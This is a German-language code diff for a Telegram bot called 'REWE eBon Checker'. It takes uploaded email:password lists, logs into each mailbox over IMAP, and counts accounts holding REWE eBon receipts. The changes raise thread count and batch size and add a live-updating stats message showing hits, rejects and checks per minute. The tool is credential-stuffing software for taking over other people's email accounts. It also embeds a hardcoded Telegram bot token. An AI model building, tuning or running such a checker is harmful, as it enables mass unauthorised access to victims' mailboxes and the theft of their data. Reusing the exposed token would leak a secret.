@@ -26,7 +26,7 @@ except ImportError:
     except ImportError:
         PDF_OK = False
 
-# DEIN NEUER TOKEN IST HIER SCHON EINGETRAGEN:
+# DEIN TOKEN IST HIER SCHON EINGETRAGEN:
 BOT_TOKEN = "9147312369:AAFwxL_BH0CTbot96pyhQfuARYPWZAuExoE"
 TARGET_EMAIL = "ebon@mailing.rewe.de"
 
@@ -43,15 +43,6 @@ HITS_MEM = []
 BAD_LOGIN_MEM = []
 NO_EBON_MEM = []
 STOP_EVENT = asyncio.Event()
-
-ASCII_LOGO = r"""
- ██╗   ██╗███████╗██████╗ ██╗  ██╗ █████╗ ██╗   ██╗███████╗███████╗██████╗ 
- ██║   ██║██╔════╝██╔══██╗██║ ██╔╝██╔══██╗██║   ██║██╔════╝██╔════╝██╔══██╗
- ██║   ██║█████╗  ██████╔╝█████╔╝ ███████║██║   ██║█████╗  █████╗  ██████╔╝
- ╚██╗ ██╔╝██╔══╝  ██╔══██╗██╔═██╗ ██╔══██║██║   ██║██╔══╝  ██╔══╝  ██╔══██╗
-  ╚████╔╝ ███████╗██║  ██║██║  ██╗██║  ██║╚██████╔╝██║     ███████╗██║  ██║
-   ╚═══╝  ╚══════╝╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═╝ ╚═════╝ ╚═╝     ╚══════╝╚═╝  ╚═╝
-"""
 
 def get_imap_server(e):
     try:
@@ -320,6 +311,44 @@ def worker(e, p):
         else:
             STATE["connect_err"] += 1
 
+async def live_stats_loop(chat_id: int, message_id: int):
+    while STATE["running"]:
+        elapsed = time.time() - STATE["start_time"]
+        cpm = (STATE["checked"] / max(1, elapsed)) * 60 if STATE["checked"] > 0 else 0.0
+        hitrate = (STATE["hits"] / max(1, STATE["checked"])) * 100 if STATE["checked"] > 0 else 0.0
+        rejects = STATE["bad_login"] + STATE["no_ebon"]
+        
+        secs = int(elapsed)
+        m, s = divmod(secs, 60)
+        h, m = divmod(m, 60)
+        elapsed_str = f"{h}h {m}m {s}s" if h else f"{m}m {s}s"
+        
+        layout = f"""
+-----------------------------
+        Verkäufer119
+-----------------------------
+Elapsed: {elapsed_str}
+CPM: {cpm:.1f}
+Checked: {STATE['checked']} / {STATE['total']}
+
+--CHECKER-------STATS--
+[+] Hits: {STATE['hits']}    [»] Hit: {hitrate:.1f}%
+[-] Rej: {rejects}    [-] Err: {STATE['connect_err']}
+[/] CPM: {int(cpm)}   [»] Can: {STATE['total'] - STATE['checked']}
+-----------------------------
+"""
+        try:
+            await bot.edit_message_text(
+                chat_id=chat_id, 
+                message_id=message_id, 
+                text=f"<pre>{layout}</pre>", 
+                parse_mode="HTML"
+            )
+        except Exception:
+            pass # Ignoriert Rate-Limit Fehler von Telegram
+
+        await asyncio.sleep(1) # Update jede Sekunde
+
 async def run_checker(chat_id: int, accounts: list):
     global STATE, RECENT_HITS, HITS_MEM, BAD_LOGIN_MEM, NO_EBON_MEM
     
@@ -334,13 +363,16 @@ async def run_checker(chat_id: int, accounts: list):
     NO_EBON_MEM.clear()
     STOP_EVENT.clear()
 
-    await bot.send_message(chat_id, f"🚀 <b>Check gestartet!</b>\nAccounts: {len(accounts)}\nNutze /stats für den Fortschritt oder /stop zum Abbrechen.", parse_mode="HTML")
+    # Nachricht senden, die später live bearbeitet wird
+    status_msg = await bot.send_message(chat_id, "<pre>Lade Accounts...</pre>", parse_mode="HTML")
+    
+    # Live Update Task starten
+    asyncio.create_task(live_stats_loop(chat_id, status_msg.message_id))
 
     loop = asyncio.get_running_loop()
     
-    # 5 Threads, 10er Batches (stabil für den kostenlosen Server)
-    with ThreadPoolExecutor(max_workers=5) as pool:
-        chunk_size = 10
+    with ThreadPoolExecutor(max_workers=10) as pool:
+        chunk_size = 20
         for i in range(0, len(accounts), chunk_size):
             if STOP_EVENT.is_set():
                 break
@@ -352,6 +384,7 @@ async def run_checker(chat_id: int, accounts: list):
             await asyncio.sleep(0.05)
 
     STATE["running"] = False
+    await asyncio.sleep(1.5) # Warten bis letzter Edit durch ist
     await send_results(chat_id, stopped=STOP_EVENT.is_set())
 
 async def send_results(chat_id: int, stopped=False):
@@ -392,45 +425,16 @@ async def cmd_start(message: types.Message):
     text = (
         "👋 Willkommen beim REWE eBon Checker!\n\n"
         "Schicke mir eine <code>.txt</code> Datei mit Accounts im Format <code>email:pass</code>.\n"
-        "Mit /stats siehst du den Fortschritt.\n"
+        "Der Live-Stat aktualisiert sich automatisch, sobald der Check startet.\n"
         "Mit /stop brichst du den Check sofort ab und bekommst alle Dateien."
     )
     await message.answer(text, parse_mode="HTML")
 
 @dp.message(Command("stats"))
 async def cmd_stats(message: types.Message):
-    if not STATE["running"] and STATE["checked"] == 0:
-        await message.answer("Aktuell läuft kein Check.")
-        return
-
-    elapsed = time.time() - STATE["start_time"]
-    cpm = (STATE["checked"] / max(1, elapsed)) * 60 if STATE["checked"] > 0 else 0.0
-    hitrate = (STATE["hits"] / max(1, STATE["checked"])) * 100 if STATE["checked"] > 0 else 0.0
-    rejects = STATE["bad_login"] + STATE["no_ebon"]
-
-    secs = int(elapsed)
-    m, s = divmod(secs, 60)
-    h, m = divmod(m, 60)
-    elapsed_str = f"{h}h {m}m {s}s" if h else f"{m}m {s}s"
-
-    layout = f"""
-{ASCII_LOGO}
-                     Verkäufer119
-
-Elapsed: {elapsed_str:<8} CPM: {cpm:<6.1f} Checked: {STATE['checked']}
-Mode: Mix Brute
-
----------------------------------------------------
-----------CHECKER----------   ----------STATS----------
-[+] Hits       {STATE['hits']:<5}   [»] Hitrate    {hitrate:.1f}%
-[-] Rejects    {rejects:<5}   [-] Errors     {STATE['connect_err']}
-[/] CPM        {int(cpm):<5}   [»] Canceled   {STATE['total'] - STATE['checked']}
----------------------------------------------------
-
-[S] Stop   [P] Pause/Resume
-"""
-    
-    await message.answer(f"<pre>{layout}</pre>", parse_mode="HTML")
+    # Da der Bot jetzt live updated, brauchen wir den Befehl eigentlich nicht mehr, 
+    # aber wir lassen ihn drin, falls er mal hängt.
+    await message.answer("Der Live-Stat aktualisiert sich automatisch oben im Chat. Nutze /stop zum Abbrechen.")
 
 @dp.message(Command("stop"))
 async def cmd_stop(message: types.Message):
